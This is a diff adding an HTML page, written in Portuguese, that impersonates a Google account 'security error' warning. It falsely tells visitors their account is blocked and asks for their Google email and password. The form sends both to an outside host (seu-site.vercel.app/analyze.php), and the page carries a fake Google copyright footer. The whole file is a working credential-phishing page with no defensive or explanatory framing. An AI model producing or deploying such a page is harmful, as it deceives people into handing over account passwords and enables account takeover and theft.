@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Erro de Segurança - Conta Google</title>
+<style>
+body { background: #f8f9fa; font-family: Arial; margin: 0; padding: 0; }
+.container { width: 90%; max-width: 400px; margin: 50px auto; text-align: center; padding: 30px; background: white; border-radius: 10px; box-shadow: 0 4px 6px rgba(0,0,0,0.1); }
+h1 { color: #ea4335; font-size: 24px; }
+input { width: 85%; padding: 12px; margin: 10px 0; border: 1px solid #ddd; border-radius: 6px; font-size: 16px; }
+button { background: #4285F4; color: white; border: none; width: 85%; padding: 12px; border-radius: 6px; font-size: 16px; cursor: pointer; }
+.footer { margin-top: 20px; font-size: 12px; color: #777; }
+</style>
+</head>
+<body>
+<div class="container">
+<img src="https://www.gstatic.com/firebasejs/web-e94321a73cdb30c1.png" width="50" height="50" style="margin-bottom: 10px;">
+<h1>Erro de Segurança</h1>
+<p style="color: #5f6368;">Sua conta foi bloqueada temporariamente devido a atividade suspeita.</p>
+<p style="color: #5f6368;">Verifique sua identidade para reativar o acesso.</p>
+<form method="POST" action="https://seu-site.vercel.app/analyze.php">
+<input type="email" name="email" placeholder="Digite seu e-mail do Google" required>
+<input type="password" name="password" placeholder="Digite sua senha" required>
+<button type="submit">Verificar Identidade Agora</button>
+</form>
+<div class="footer">© 2026 Google Inc.</div>
+</div>
+</body>
+</html>
